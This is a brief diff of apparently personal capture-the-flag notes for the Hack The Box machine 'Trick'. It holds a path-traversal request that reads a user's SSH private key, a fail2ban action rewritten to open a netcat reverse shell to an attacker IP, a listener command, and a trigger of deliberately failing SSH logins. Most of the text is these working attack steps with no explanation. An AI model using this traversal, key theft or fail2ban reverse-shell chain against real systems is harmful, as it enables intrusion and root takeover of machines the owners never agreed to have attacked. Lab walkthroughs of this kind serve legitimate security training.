@@ -1,0 +1,12 @@
+hosts:
+trick.htb trick preprod-payroll.trick.htb preprod-marketing.trick.htb
+
+GET /index.php?page=..././..././..././..././..././home/michael/.ssh/id_rsa
+--> ssh
+
+/etc/fail2ban/action.d/iptables-multiport.conf:
+actionban = /usr/bin/nc -e /usr/bin/bash 10.10.14.91 4554
+
+$ nc -lvnp 4554
+
+--> fail ssh login --> ban
